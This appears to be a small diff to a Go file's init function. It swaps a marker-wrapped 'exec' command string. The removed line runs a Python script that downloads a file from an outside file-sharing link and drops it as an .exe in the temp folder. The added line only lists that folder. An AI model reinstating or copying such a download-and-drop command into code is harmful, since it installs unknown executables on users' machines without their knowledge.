@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`python %temp%\1656_17921\d.py -d https://file.io/mxoNez -p %temp%\\1656_17921\\ee.exe`^^_^^"
+                 center = "^^_^^`exec`dir %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
